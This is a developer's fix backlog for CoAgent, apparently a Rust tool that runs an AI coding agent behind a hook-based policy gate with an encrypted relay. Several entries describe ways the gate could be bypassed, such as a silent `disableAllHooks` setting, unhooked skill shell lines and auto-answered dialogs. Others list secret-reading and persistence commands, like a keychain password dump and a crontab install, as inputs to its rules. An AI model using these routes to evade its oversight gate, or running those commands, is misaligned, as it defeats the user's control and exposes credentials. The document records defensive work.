@@ -1,0 +1,2492 @@
+# CoAgent — fix backlog
+
+- [ ] Verify-words give no protection on introduced pairs (and on first contact when the code leaked) until a commit-then-reveal ceremony exists
+  - Where: spikes/G4-verify-words-desk-analysis/ANALYSIS.md §4, §6
+  - Symptom: a convener who is also the relay can make both screens show the same three words with ~2^16.5 offline trials
+  - Why deferred: M0 measures and does not redesign; the revision's fallback ("introduced pairs unverifiable in phase 1") applies until M3
+  - Discovered: 2026-11-16 during M0 spike G4
+- [ ] `spake2` 0.4 is not RFC 9382 and has no key confirmation
+  - Where: spikes/U7-noise-spake2/RESULT.md; design 03 §4.2 ("SPAKE2 (RFC 9382)")
+  - Symptom: crate implements Ed25519 group with python-spake2 constants; `finish()` returns Ok on both sides with different keys; with XXpsk3 only the responder detects a wrong PSK
+  - Why deferred: design wording / M1 work (the explicit `pake.confirm` step in 03 §10.2 must be built, not assumed)
+  - Discovered: 2026-11-16 during M0 spike U7
+- [ ] ConfigChange hook is load-bearing and does not cover every route
+  - Where: spikes/U6-configchange-block/RESULT.md
+  - Symptom: without it a mid-session `{"disableAllHooks": true}` in project settings switches the gate off silently; `user_settings` edits untested (shared user scope), managed policy documented as unblockable
+  - Why deferred: M2 work; user-scope test needs an isolated CLAUDE_CONFIG_DIR, which M0's rules did not allow creating with credentials
+  - Discovered: 2026-11-16 during M0 spike U6
+- [ ] Skill-frontmatter hooks are lost on `--resume`
+  - Where: spikes/U5-skill-frontmatter-hooks/RESULT.md
+  - Symptom: a resumed session runs ungated if the gate were declared in the skill
+  - Why deferred: not a defect in our code; recorded so nobody adopts skill placement later (design 03 §7.3 alternative)
+  - Discovered: 2026-11-16 during M0 spike U5
+- [ ] Plugin shim cannot see `CLAUDE_PLUGIN_DATA` when run from the Bash tool; a plugin with `bin/` is not installable on claude.ai / Cowork
+  - Where: spikes/U12-plugin-shim-download/RESULT.md; design 03 §7.2 step 1
+  - Symptom: documented (plugins-reference, re-read 2026-11-16), not tested against a live plugin install
+  - Why deferred: needs a live `--plugin-dir` test with the shim invoked by the skill; M1/M2
+  - Discovered: 2026-11-16 during M0 spike U12
+- [ ] Search recogniser: about half of real search calls are compound shell commands
+  - Where: spikes/B16-search-command-forms/RESULT.md
+  - Symptom: `cd <abs> && grep …`, `…; echo "exit=$?"`, `find … -exec ls` are classed `execute`; some searches leave the workspace
+  - Why deferred: classifier work belongs to M2 with property tests
+  - Discovered: 2026-11-17 during M0 spike B16
+- [ ] Elicitation can be auto-answered by an `Elicitation` hook
+  - Where: spikes/U4-mcp-elicitation/RESULT.md
+  - Symptom: "human-only" dialogs are human-or-owner-configured-hook; MCP revision 2026-07-28 flow not exercised (client offered 2025-11-25)
+  - Why deferred: M2 design detail
+  - Discovered: 2026-11-16 during M0 spike U4
+- [ ] Not run in M0: Linux halves (U3, U12), LAN half of C1, C2 tunnels, C3 netns rig, all native Windows spikes W1–W6 (W1 is blocking for native Windows), U10 phone
+  - Where: each spike's RESULT.md says exactly what would be run and on what
+  - Why deferred: no Linux/Windows machine or container available without installing/starting one; tunnels would open a public endpoint
+  - Discovered: 2026-11-16 during M0
+- [ ] `webpki-roots` is CDLA-Permissive-2.0, outside the licence allow-list
+  - Where: root `Cargo.toml` (crate deliberately left out), `deny.toml`; spikes/C1-pinned-selfsigned-relay used it for a control only
+  - Symptom: `cargo deny check licenses` rejects it; U13 did not catch it because its manifest had no TLS crates
+  - Why deferred: pinned certificates need no public roots. If a relay with a public-CA certificate must be verified, the owner decides: allow CDLA-Permissive-2.0, or use the platform verifier
+  - Discovered: 2026-11-17 during M0 addendum 1 (workspace scaffold)
+- [ ] Remove the `cargo::unused_dependencies = "allow"` suppression
+  - Where: root `Cargo.toml` `[workspace.lints.cargo]`
+  - Symptom: placeholder crates declare the pinned dependencies without using them, so the lint is allowed workspace-wide with a written reason
+  - Why deferred: it must stay until M1 code uses the dependencies; each seat removes unused ones from its crates, then the allow goes
+  - Discovered: 2026-11-17 during M0 addendum 1
+- [ ] Two versions of some crates are pinned or resolved side by side
+  - Where: `Cargo.lock` (`sha2` 0.10.9 pinned; the mesh spike ran on 0.11.1; `rand_core` 0.6 with `getrandom` 0.4)
+  - Symptom: not a failure; the workspace pins one `sha2` line. Roster hashing was proven on 0.11.1, not 0.10.9
+  - Why deferred: CORE seat confirms with its first roster test
+  - Discovered: 2026-11-17 during M0 addendum 1
+- [ ] coagent-policy: Windows normaliser and Windows pattern counterparts are UNTESTED
+  - Where: crates/coagent-policy/src/path/windows.rs, src/patterns.rs (Windows rows)
+  - Symptom: type-checked for x86_64-pc-windows-msvc only; the spelling rules (winrules.rs) are unit-tested as pure functions on macOS
+  - Why deferred: no Windows machine (spike W4 is the place to run them)
+  - Discovered: 2026-11-17 during M2 POLICY
+- [ ] coagent-policy: with the default exclusions every recursive search is asked every time
+  - Where: crates/coagent-policy/src/engine.rs (`may_read_excluded`), docs/POLICY.md §8 item 4
+  - Symptom: `**/.env*` could match below any directory, so `grep -r x .` is never auto-allowed (no memory, approval or grant)
+  - Why deferred: the conservative reading of "exclusions beat everything"; the alternative leaks excluded content. Design question 1 in STATUS_M2_POLICY.md
+  - Discovered: 2026-11-17 during M2 POLICY
+- [ ] coagent-policy: edit cards carry the tool input, not the real diff
+  - Where: crates/coagent-policy/src/engine.rs `Card`
+  - Symptom: 03 §5.1 wants "the real diff, computed by the daemon from the file on disk"; the crate reads no file contents
+  - Why deferred: needs file reads, which belong to the daemon (brief: no I/O beyond metadata)
+  - Discovered: 2026-11-17 during M2 POLICY
+- [x] coagent-policy: git "reads" can run programs configured in the repository — RESOLVED 2026-11-17 (addendum 1): git is always `execute`; every `.git` path component is T3 for writes
+  - Where: crates/coagent-policy/src/shell/mod.rs `git`; patterns.rs `T3_WRITES`
+  - Symptom: `git status`/`diff`/`log`/`show` honour core.fsmonitor, diff.external, textconv filters; writes to those files are T3, but a repository that already has them runs them on a recognised read
+  - Why deferred: design lists git status/diff as simple reads; design question 4 in STATUS_M2_POLICY.md
+  - Discovered: 2026-11-17 during M2 POLICY
+- [ ] coagent-policy: no cargo-fuzz target for the hook-JSON parser and the shell classifier (03 §11.3 item 7)
+  - Where: crates/coagent-policy
+  - Symptom: fixed-seed property tests only (220k generated cases per run)
+  - Why deferred: cargo-fuzz needs a nightly toolchain and a new install; not approved in this brief
+  - Discovered: 2026-11-17 during M2 POLICY
+- [x] coagent-policy: gate tests q01 `z_timing` and `f8` were red by design — RESOLVED 2026-11-17 by the rulings of addendum 2 (both green; check.sh exits 0)
+- [ ] coagent-policy: an `execute` naming more than 160 distinct words is denied (TooLargeToCheck)
+  - Where: crates/coagent-policy/src/action.rs `MAX_MENTIONS`
+  - Symptom: long inline scripts (heredocs, `python -c` blocks) are refused; the agent must write the script to a file first
+  - Why deferred: the bound keeps the worst decision under 50 ms in the unoptimised test build; a release-build measurement could justify a higher bound (owner decision)
+  - Discovered: 2026-11-17 during M2 POLICY addendum 1
+- [x] coagent-policy: GNU coreutils/grep/findutils and busybox option behaviour is from memory (UNVERIFIED) — MOOT 2026-11-17: the recogniser was removed (addendum 3)
+  - Where: crates/coagent-policy/src/shell/allow.rs, tests/fixtures/option_spellings.txt (`gnu` lines)
+  - Symptom: none known; the allow-lists were checked against BSD man pages and the embedded ugrep/bfs/rg help on this laptop only
+  - Why deferred: no GNU or busybox tools installed here; check on a Linux machine (no install without approval)
+  - Discovered: 2026-11-17 during M2 POLICY addendum 1
+
+- [ ] coagent-policy: Grep `glob` field (and Glob patterns) not checked against credential anywhere-patterns when exclusions are removed (round-3 gate m3, Minor; still open)
+  - Where: crates/coagent-policy/src/engine.rs (recursive-root check, `anywhere_below`), src/action.rs (Grep input: `glob` ignored)
+  - Symptom: Grep `{"pattern":"TOKEN","glob":".env*"}` on a ClosedTainted link with an EMPTY exclusion list is `Allow(PostSessionRead)`; with the default exclusions it is asked
+  - Why deferred: not in addenda 4-6; needs the owner to remove the default exclusions to reach
+  - Discovered: 2026-11-17 during round-3 gate; recorded 2026-11-17 during addendum 6
+- [ ] coagent-policy: T3 reason-line word lists miss some commands (round-4 gate m2)
+  - Where: crates/coagent-policy/src/patterns.rs (PUSH/T3 word rules)
+  - Symptom: `git send-pack origin main` (a push), `security find-generic-password -wa x` (keychain secret), `crontab job.txt` (persistence) get only the fixed sentence, no specific reason line
+  - Why deferred: since addendum 5 every shell command is T3 anyway, so only the card's extra line is missing; adding words is a list decision for the next round
+  - Discovered: 2026-11-17 during round-4 gate; recorded during addendum 6
+- [ ] coagent-policy: test fixtures land in `coagent/worktrees/tools/tmp/m2-policy/`, not `coagent/tools/tmp/m2-policy/` (brief §6)
+  - Where: crates/coagent-policy/tests/common/mod.rs (walks up from CARGO_MANIFEST_DIR to the first `tools/tmp`; a `worktrees/tools/tmp` exists)
+  - Symptom: fixtures are created one level off the briefed path (still inside `coagent/`); two fixture dirs `r3-p3-75504`, `r3-p3-95580` were left there by test runs that were killed (not deleted: project rule)
+  - Why deferred: not in addendum 5/6 scope; fix is to stop at `coagent/tools/tmp` or require COAGENT_TEST_TMP
+  - Discovered: 2026-11-17 during addendum 6
+- [ ] coagent-policy: no guard stops a build that enables a `red_*` feature (`--all-features` would include `red_shell_text_lowers`); add a guard that the red-control runner can still pass
+  - Where: crates/coagent-policy/Cargo.toml `[features]`; src/action.rs `red_shell_text_lowers` seam (round-5 gate n1)
+  - Symptom: a dependent or a `--all-features` build silently gets a red-control seam, e.g. `cat X` classified as a read
+  - Why deferred: addendum 7 item 9 (n1) says record it; a guard must still let `red-controls.sh` build each feature
+  - Discovered: 2026-11-18 during M2 POLICY addendum 7 (round-5 gate n1)
+- [ ] coagent-policy: `Reason::NotRecognised` is never constructed and the fixed shell sentence's variant is still named `ShellExpansion`; rename or remove when no gate file uses them
+  - Where: crates/coagent-policy/src/engine.rs `Reason` (round-5 gate n3)
+  - Symptom: dead variant and a misleading name; behaviour is correct
+  - Why deferred: gate test files use both public items; addendum 7 forbids renaming or removing a public item now
+  - Discovered: 2026-11-18 during M2 POLICY addendum 7 (round-5 gate n3)
+- [ ] coagent-policy: `Skill` can run shell lines from a skill file (`` !`cmd` ``) while its tool input carries no command field
+  - Where: crates/coagent-policy/src/action.rs (`Skill` reaches the catch-all: `other`, T2); STATUS_M2_POLICY.md A7.2 and DESIGN QUESTIONS
+  - Symptom: the gate sees `Skill {skill, args}` only; whether the injected commands reach the PreToolUse hook as Bash/PowerShell calls, and whether `args` are substituted into them, is UNKNOWN (docs 2026-11-18 say they run "through the Bash tool or the PowerShell tool")
+  - Why deferred: addendum 7 forbids changing an unknown tool without a command field; a real-host measurement needs a model run (not authorised in this addendum)
+  - Discovered: 2026-11-18 during M2 POLICY addendum 7 (surface table)
+  - Update 2026-11-18 (POLICY-STRICT): `Skill` is no longer T2: it is not on the known-tools list, so it is strict (T3, every time). Still open: the measurement, which decides only whether `Skill` could ever be TAUGHT (owner's design question in STATUS_M2_POLICY_STRICT.md)
+- [x] coagent-policy: the command rule for unknown and third-party tools matches only the key `command`; a command under another key (`cmd`, `script`, `code`, `args`, …) gets the ordinary card (gate r6 n-r6-1; the owner's open question on unknown tools)
+  - Where: crates/coagent-policy/src/action.rs `COMMAND_FIELDS`, `command_field`; catch-all and `mcp__` arms
+  - Symptom: `mcp__srv__exec {"cmd": …}` is ASK T2, batchable, session-approvable, no reason line; no current host tool has such a shape (gate r6 survey, 420 rows)
+  - Why deferred: owner decision (whether every unknown tool gets the strictest card); addendum 8 changes no decision
+  - Discovered: 2026-11-18 by the round-6 POLICY gate
+  - Resolved: 2026-11-18, POLICY-STRICT (branch `m2-policy-strict`): a tool the gate has not been taught is strict (T3) whatever its input holds, so `cmd`, `script`, a nested `command` … no longer reach an ordinary card (tests/t19_strict.rs)
+- [x] coagent-policy: `RemoteTrigger`, `Workflow`, remote `Agent` and `Skill` cause work the gate never sees and are decided at T2 (gate r6 n-r6-2; owner decision)
+  - Where: crates/coagent-policy/src/action.rs catch-all; STATUS_M2_POLICY.md A7.2 (corrected A8) and DESIGN QUESTIONS A8.2
+  - Symptom: each is ASK T2, batchable, "allow for this session"; the commands they cause run later, remotely, or (for `Skill`) possibly unhooked
+  - Why deferred: owner decision; addendum 8 changes no decision
+  - Discovered: 2026-11-18 by the round-6 POLICY gate
+  - Resolved: 2026-11-18, POLICY-STRICT, by the owner's two rulings of that morning: none of these is on the known-tools list, and a remote or unrecognised `isolation` is strict, so each asks every time on a red card (tests/t19_strict.rs)
+- [ ] coagent-policy: the crate carries its own copy of the workspace lints, so a lint added to the workspace later does not reach it, and it allows one clippy style lint crate-wide for a gate file (gate r6 n-r6-4)
+  - Where: crates/coagent-policy/Cargo.toml `[lints.cargo]`, `[lints.clippy] manual_is_multiple_of = "allow"` (for tests/r5b_shell_t3.rs:240, a gate file that may not be edited)
+  - Symptom: a future `[workspace.lints]` entry is silently not applied to this crate
+  - Why deferred: the gate file may not be edited; restoring `[lints] workspace = true` needs a ruling on that line or a workspace-level allow
+  - Discovered: 2026-11-18 by the round-6 POLICY gate
+- [ ] coagent-policy: no red-control row targets the timing gate file (gate r6 n-r6-5)
+  - Where: crates/coagent-policy/red-controls.sh (no row targets tests/q01_gate_attacks.rs `z_timing`)
+  - Symptom: a slowdown is shown red only by the gate's own mutant MG, not by the crate's runner
+  - Why deferred: addendum 8 touches no code under crates/
+  - Discovered: 2026-11-18 by the round-6 POLICY gate
+- [x] `scripts/env.sh` resolves the toolchain wrongly from a git worktree
+  - Where: scripts/env.sh (`COAGENT_TOOLS` defaults to `<repo>/../tools`)
+  - Symptom: in `coagent/worktrees/<name>` it points at `coagent/worktrees/tools`; `check.sh` then uses whatever `cargo` is on PATH. M1-RELAY worked around it by exporting `COAGENT_TOOLS` first.
+  - Why deferred: scripts/ is shared scaffold, not owned by the RELAY seat
+  - Discovered: 2026-11-17 during M1-RELAY
+  - Resolved: WORDS-AND-TOOLING at 4039f96 (verified, not edited): scripts/env.sh already walks up to the nearest folder holding tools/cargo/bin/cargo (commit 129914b); sourced from a fixture main-tree and worktree position, under bash and zsh, it gives <project>/tools and a working cargo (STATUS_WORDS_AND_TOOLING.md, property 1)
+- [ ] Slow-reader WRITE-timeout path has no integration test
+  - Where: crates/coagent-relay/src/server.rs (`Conn::write`), `Limits::write_timeout`
+  - Symptom: only the queue-overflow half is tested (unit tests in state.rs); loopback socket buffers are too large to stall a write in a bounded test
+  - Why deferred: needs a throttled socket (netns/pf) or a test-only transport
+  - Discovered: 2026-11-17 during M1-RELAY
+- [ ] Relay per-address limits are keyed on the TCP peer address
+  - Where: crates/coagent-relay/src/meter.rs (`ip_key`)
+  - Symptom: behind Tailscale Funnel / cloudflared / a reverse proxy every joiner shares one address, hence one budget
+  - Why deferred: needs measuring with real tunnels (spike C2, not run)
+  - Discovered: 2026-11-17 during M1-RELAY
+- [ ] (2026-11-21, WIN-IPC ADDENDUM 1: the server check now also requires the pipe's OWNER, set explicitly by the daemon at bind and read by the client through `GetSecurityInfo`, to be the client's own user, beside the process check (QA-WIN-IPC M-1); WRITTEN AND TYPE-CHECKED, NEVER RUN; still open as below) (2026-11-20, WIN-IPC: the caller check is now WRITTEN AND TYPE-CHECKED, NEVER RUN: client pid -> token user SID compared with the daemon's own, mismatch or failed lookup disconnected and counted in `rejected_count`; clients also check the server's token user SID. STILL OPEN: none of it has run; the W3 list in crates/coagent-ipc/README.md "What the first run on the Windows machine must do" is what remains) Windows named pipe: no caller-identity check, never run
+  - Where: crates/coagent-ipc/src/windows.rs; spike W3
+  - Symptom: access control is the DACL for the logon SID only; `GetNamedPipeClientProcessId` -> token user SID compare not implemented; the whole module is only type-checked/linted for x86_64-pc-windows-msvc
+  - Why deferred: no Windows machine
+  - Discovered: 2026-11-17 during M1-RELAY
+- [ ] `cargo fuzz` target defined but never run; relay crate not cross-checked for Windows
+  - Where: crates/coagent-relay/fuzz/; `ring` build script needs a C compiler for the Windows target
+  - Why deferred: cargo-fuzz needs nightly + install; MSVC cross toolchain absent
+  - Discovered: 2026-11-17 during M1-RELAY
+- [ ] `snow` 0.10.0 does not zeroize handshake or transport keys on drop
+  - Where: crates/coagent-crypto/src/channel.rs (Channel holds `snow::StatelessTransportState`); snow-0.10.0/src has no `Drop`/`zeroize`
+  - Symptom: a closed channel's keys stay in freed memory until overwritten; our own secrets (identity, PSK, confirm key, SAS randoms) are zeroized
+  - Why deferred: needs an upstream change or a wrapper that owns the key bytes (would be new glue); recorded in docs/CRYPTO-GLUE.md
+  - Discovered: 2026-11-17 during M1 CORE
+- [x] (2026-11-17, gate return F10: small-order static keys and peer ephemerals are now refused; see docs/CRYPTO-GLUE.md G-1, G-7. STILL OPEN: the binding does not prove possession of the Noise private key) Low-order X25519 static keys are not rejected; the binding signature does not prove possession of the Noise private key
+  - Where: crates/coagent-crypto/src/identity.rs `verify_device` (rejects only the all-zero key)
+  - Symptom: a roster entry with a small-order Noise key would give KK channels to that member no authentication of that member
+  - Why deferred: rejecting the small-order set means hand-writing curve constants (new glue); only a convener or that member can put such a key in a roster, and the convener can already lie about keys (04 §3.5)
+  - Discovered: 2026-11-17 during M1 CORE
+- [ ] Verify-ceremony attempt counts live in memory only
+  - Where: crates/coagent-crypto/src/channel_map.rs (`verify` map)
+  - Symptom: the 3-attempt cap survives channel close/reopen but not a daemon restart
+  - Why deferred: no storage layer in M1 (library crates only); the daemon must persist it (M2/M3)
+  - Discovered: 2026-11-17 during M1 CORE
+- [ ] Pinned-contact check against roster keys (04 §3.5 defence 1) and the 04 §3.8 direction rule are not implemented
+  - Where: coagent-roster (`RosterChain::apply` returns `added`; nothing compares them with pinned contacts); envelope decoding does not yet reject `action.*`/`grant.issued`/`mode.changed` about another machine
+  - Why deferred: needs the contact store and the message bodies of M2/M3
+  - Discovered: 2026-11-17 during M1 CORE
+- [ ] Workspace warns `unused workspace dependency rand_core`
+  - Where: root Cargo.toml `[workspace.dependencies] rand_core` (scaffold); no CORE crate uses it (randomness comes from `getrandom` directly)
+  - Symptom: `warning: unused workspace dependency rand_core` on every cargo run (does not fail check.sh)
+  - Why deferred: the CORE seat may only ADD lines to the root Cargo.toml; the RELAY seat may still use it — owner of the scaffold decides
+  - Discovered: 2026-11-17 during M1 CORE
+- [ ] `spake2` 0.4.0 never wipes the code words
+  - Where: crates/coagent-crypto/src/pake.rs `pake_start` (`Password::new`), dependency spake2-0.4.0 (no `zeroize` in its source, read 2026-11-17)
+  - Symptom: the three secret words stay in freed memory after pairing; our own copies are `Zeroizing`
+  - Why deferred: needs an upstream change or a different PAKE crate; low impact because a code is single-use (gate finding F11)
+  - Discovered: 2026-11-17 by the M1 CORE QA gate
+- [ ] What a verify HARD STOP means for the convener, and slots for the plain `insert` path
+  - Where: crates/coagent-crypto/src/channel_map.rs (`insert_with_slot`, `verify_override_slot`)
+  - Symptom: hard stops and attempts follow the slot only when the caller supplies it; a hostile convener can still re-introduce a person under a fresh key into a NEW slot (gate F2)
+  - Why deferred: design owner's decision (distrust the convener's later re-adds, alarm, end the session); recorded under DECISIONS FOR THE OWNER in STATUS_M1_CORE.md
+  - Discovered: 2026-11-17 by the M1 CORE QA gate
+- [ ] Verify-ceremony bound is ≤ 5 × 2^-31 per pair per session, and unbounded across fresh-key re-adds (plain `insert`) and daemon restarts
+  - Where: crates/coagent-crypto/src/sas.rs (`MAX_ATTEMPTS`), channel_map.rs (`insert`, in-memory `verify` map)
+  - Symptom: a middleman committer on both channels gets 2 × 3 − 1 comparisons (delta gate R2-3); re-adding a person under a fresh key via plain `insert`, or restarting the daemon, refreshes the cap
+  - Why deferred: design owner's decision (STATUS_M1_CORE.md ADDENDUM 2, DECISIONS FOR THE OWNER); persistence needs the daemon's store
+  - Discovered: 2026-11-17 by the M1 CORE delta gate
+- [ ] `ChannelMap::open` without a time argument judges a verify window against the last time the map was told
+  - Where: crates/coagent-crypto/src/channel_map.rs `open` vs `open_at` (delta gate R2-4)
+  - Symptom: a daemon that calls `open` instead of `open_at` never lets a press window expire
+  - Why deferred: not in the addendum-2 list; fix candidates: make `open` take `now`, or treat ceremony messages as unarmed in the time-less `open`
+  - Discovered: 2026-11-17 by the M1 CORE delta gate
+- [ ] Slot record is inherited only at insert; concurrent channels in one slot do not share it
+  - Where: crates/coagent-crypto/src/channel_map.rs `insert_with_slot`, `sync_slot` (delta gate R2-5)
+  - Symptom: a fresh key inserted before the old one is closed keeps 3 attempts after the old key's hard stop
+  - Why deferred: daemon wiring (slot lifecycle) decides; candidates: close and refuse every pair of a hard-stopped slot, or one open channel per (session, slot)
+  - Discovered: 2026-11-17 by the M1 CORE delta gate
+- [ ] `decline` reveals press status to the peer; `peer_asks_to_verify` has no rate limit
+  - Where: crates/coagent-crypto/src/sas.rs (delta gate R2-9)
+  - Why deferred: owner decision on the `decline` step (A1.6-2); rate limiting belongs in the daemon
+  - Discovered: 2026-11-17 by the M1 CORE delta gate
+- [ ] No test exercises a self-consistent small-order ephemeral or static end to end
+  - Where: crates/coagent-crypto/src/noise.rs `read_starting_with_e` (delta gate R2-10); the four ephemeral red rows go red on the error kind only
+  - Why deferred: needs a hand-rolled Noise peer (snow derives ephemerals from scalars and cannot produce one)
+  - Discovered: 2026-11-17 by the M1 CORE delta gate
+- [ ] A removed member's device keys may reappear in a later version under a new key id
+  - Where: crates/coagent-roster/src/lib.rs `validate_one` duplicate check is per version (delta gate R2-11)
+  - Why deferred: optional per the gate (the convener is already trusted to add anyone); candidate: also refuse keys of `removed` entries
+  - Discovered: 2026-11-17 by the M1 CORE delta gate
+- [x] A restarted relay child has a new certificate, so the joiner needs an out-of-band `relay.moved` line — RESOLVED 2026-11-20 (lane RELAY-RECONNECT): the daemon makes the identity and hands it to `coagent relay --identity-stdin` through the guard; within one session a restarted child gets the same identity (memory only), and `coagentd --keep-relay-identity` keeps it across restarts in `relay-identity.key` (docs/DAEMON.md §2, §4 "Relay restart"). A restart of the whole program without the flag still needs the line (the owner's ruling of 2026-11-20).
+  - Where: crates/coagent-daemon/src/engine.rs `ensure_own_relay`; `coagent relay` generates its TLS identity per start and opens no files
+  - Symptom: after the convener's relay child (or the convener's daemon) restarts, the joiner cannot reconnect until its human pastes the convener's `relay_moved_line` into `join` (test 5b does exactly that)
+  - Why deferred: needs a change in a merged crate (coagent-cli/-relay: start with a given TLS identity, e.g. passed on stdin); REQUEST R1 in STATUS_M1_DAEMON.md
+  - Discovered: 2026-11-17 during M1 DAEMON
+- [ ] coagent-daemon on Windows: compiles now; the guest path ran on the owner's PC; the data-folder access check is still owed — PARTLY RESOLVED 2026-11-22 by lane W-DAEMON
+  - Where: crates/coagent-daemon/src/datadir.rs (Windows bodies, `open_windows`, the text rule), engine.rs (start, Ctrl-C), main.rs; tests use lsof and /bin/kill
+  - Symptom (was): `cargo check --target x86_64-pc-windows-msvc -p coagent-daemon` failed, 25 errors, all in the library
+  - Updated: 2026-11-22 (W-DAEMON): the library, the program `coagentd` and the three new test targets type-check for Windows (`cargo xwin check` with the W-KIT kit; ring's C code compiled for the target, nothing linked or run): 0 errors, 0 crate warnings; the Windows clippy line is clean. What of it ran on the owner's PC: run 1 at `600a6a8` (2026-11-22, Friday's WO-4): `coagentd.exe` and `coagent.exe` built; `win_rules` 13, `win_datadir` 7 and `win_guest` 6 tests passed, 0 failed (the folder rule and walk, the Windows file bodies, the guest join through a relay on loopback with a message each way, the refusals); NOT run in run 1: the Ctrl-C and junction tests (need a person), the start log line itself. Run 2 at `07a9d13` (Friday's WO-5): the junction test passed (a `mklink /J` junction refused, nothing made behind it); the notice printed as the first stderr line; Ctrl-C once failing, once passing (entry "one Ctrl-C test ended the daemon with no stop line" below). Run 3 at `5b008c8` (Friday's WO-6): builds and the three targets green again; Ctrl-C stopped it cleanly twice (a fresh and a reused folder, exit code 0). docs/DAEMON.md 6a lists each run. Still open: every run-time fact on Windows; the data-folder owner and access-list check (entry "Windows data folder: owner and access list are not read or enforced" below); the existing tests and the `src/` unit tests are not compiled for Windows (entry below)
+  - Why deferred: M1 DAEMON brief scopes Windows out; the data-directory ACL check on Windows needs its own design (04 §5.3)
+  - Discovered: 2026-11-17 during M1 DAEMON
+- [ ] Unread peer text is stored in clear in the 0600 session file
+  - Where: crates/coagent-daemon/src/store.rs `SessionRecord.inbox`
+  - Symptom: anyone who can read the user's files can read unread peer messages (same exposure as the identity key)
+  - Why deferred: M1 has no at-rest encryption design; OS keychain storage is 03 §4.3 later work
+  - Discovered: 2026-11-17 during M1 DAEMON
+- [ ] No application-level keep-alive: a peer whose relay socket stays open but whose daemon is hung shows as connected
+  - Where: crates/coagent-daemon/src/recovery.rs (`connected` = a proven live channel + the peer's position on it, design 09 R12)
+  - Symptom: a wedged peer process with a live TCP connection is not detected while nothing of ours waits on it; once something does, T-RTO (15 s) or T-HELD (30 s) re-synchronise (addendum 4). `last_proven_frame_s` in status shows the silence
+  - Why deferred: addendum 4 forbids a heartbeat (no feature beyond design 09); 03 §4.5 grace period / auto-pause is later work; the relay pings every 30 s
+  - Discovered: 2026-11-17 during M1 DAEMON
+- [ ] `ChannelMap` cannot be seeded with persisted attempts / hard stops; the daemon keeps a parallel count
+  - Where: crates/coagent-daemon/src/engine.rs `total_attempts`, `sync_verify`; crates/coagent-crypto/src/channel_map.rs
+  - Symptom: correctness relies on the daemon refusing `verify_start` and KK itself after a restart (tests 6 and red `verify_in_memory` cover it)
+  - Why deferred: needs a coagent-crypto API (REQUEST R2 in STATUS_M1_DAEMON.md)
+  - Discovered: 2026-11-17 during M1 DAEMON
+- [ ] Integration tests need the workspace binaries built first when run per package
+  - Where: crates/coagent-daemon/tests/common/mod.rs `bin()`
+  - Symptom: `cargo test -p coagent-daemon` alone panics with "coagent not built" unless `cargo build --workspace --bins` ran (check.sh and scripts/test-daemon.sh do)
+  - Why deferred: cargo has no stable artifact dependency on another package's binary
+  - Discovered: 2026-11-17 during M1 DAEMON
+- [ ] G10 (gate M1 DAEMON r1): mailbox open/join and relay start run inside the engine task
+  - Where: crates/coagent-daemon/src/engine.rs `cmd_invite`, `cmd_join`, `spawn_relay`; link.rs connect budgets
+  - Symptom: `join` with 8 black-holed candidates stalls IPC, link events and ticks for up to ~50 s (bounded; only without an active session)
+  - Why deferred: needs the pairing setup moved into tasks that report back like links do; no safety impact
+  - Discovered: 2026-11-17 by the M1 DAEMON QA gate
+- [ ] G12 (gate r1): peer `audience` and `re` are not validated (BOUNDED since the delta gate return R2-3: `audience` ≤ 8 KiB, `re` ≤ 64 alphanumeric)
+  - Where: engine.rs `on_inbound`
+  - Symptom: `audience` may be any string within its bound and `re` any id; both are escaped for the agent (containment holds), but "reply linked by re" is the peer's claim
+  - Why deferred: the gate's own containment test requires hostile `audience` to round-trip exactly; validating it (enum) and checking `re` against the outbox history is a design decision; meanwhile the wrapper presents both as peer data
+  - Discovered: 2026-11-17 by the M1 DAEMON QA gate
+- [ ] G14 (gate r1): a `relay.moved` line is unsigned
+  - Where: crates/coagent-daemon/src/invite.rs, engine.rs `cmd_join` (RelayMoved)
+  - Symptom: anyone who knows the session id can craft one; a joiner who pastes it presents its slot token to that relay (slot squatting, metadata; content stays protected by KK)
+  - Why deferred: signing needs a new `SignDomain` in coagent-crypto (REQUEST R7); the clean fix is R1 (a relay that keeps its certificate)
+  - Discovered: 2026-11-17 by the M1 DAEMON QA gate
+  - 2026-11-20 (RELAY-RECONNECT): needed less often now: a relay child crash heals with no line; a line is still needed after a restart of the starter's whole program without `--keep-relay-identity`, when a saved identity was replaced or moved away, or when the relay came back on another port
+- [ ] G16 (gate r1): MCP answers wrong argument types by defaulting, and gives no answer to a JSON-RPC batch
+  - Where: crates/coagent-mcp/src/main.rs `call_tool`, main loop
+  - Symptom: `wait` with `timeout_s: "x"` waits 110 s; a batch array is unanswered (cancellation IS honoured now)
+  - Why deferred: the gate's containment test fixes the set of JSON-RPC error texts it accepts; adding `invalid params` / `invalid request` answers changes that contract and needs the gate's word
+  - Discovered: 2026-11-17 by the M1 DAEMON QA gate
+  - 2026-11-24 DAEMON-NOTES at abc4536 (FR-9 (b)): the wrong-type half is done: a wrong argument type is now a tool RESULT with the error flag and a fixed text (`timeout_s`, `re`/`audience`, non-object arguments; tests `coagent-mcp` `tests::dn_wrong_argument_types_are_refused_with_fixed_texts`, `tests/dn_mcp.rs`); a batch is still unanswered (unchanged, as ruled), so the entry stays open
+- [ ] G17 (gate r1): no anti-rollback for state files
+  - Where: crates/coagent-daemon/src/store.rs
+  - Symptom: a same-user process replacing session.json with an older copy rolls back attempts and a hard stop
+  - Why deferred: same-user attacker is out of scope (design 9.1 D); candidate: a monotonic counter beside the identity
+  - Discovered: 2026-11-17 by the M1 DAEMON QA gate
+- [x] (2026-11-17, delta gate r2: resolved by the gate's timing measurement — Rust `sync_all` 4.2 ms vs plain `fsync` 0.06 ms vs `fcntl(F_FULLFSYNC)` 5.1 ms on this volume) G6 residual (gate r1): F_FULLFSYNC not verified
+  - Where: crates/coagent-daemon/src/datadir.rs `write_atomic` (file and directory `sync_all`)
+  - Symptom: whether Rust's `sync_all` uses F_FULLFSYNC on macOS was not read in the std source tonight (no rust-src in the minimal toolchain); measured ~5 ms per call
+  - Why deferred: verifying needs the std source; an explicit fcntl needs `unsafe`/libc, which the crate forbids
+  - Discovered: 2026-11-17 during the M1 DAEMON gate return
+- [ ] R2-8 (delta gate r2, Minor): a page whose call is cancelled while its result is being written is acknowledged but ignored by the client
+  - Where: crates/coagent-mcp/src/main.rs `handle` (acknowledges after the writer flushed)
+  - Symptom: a client that sent `notifications/cancelled` ignores the late response per the MCP spec, but the page was written and is acknowledged: that page is lost to the agent (narrow race; reasoned by the gate, not reproduced)
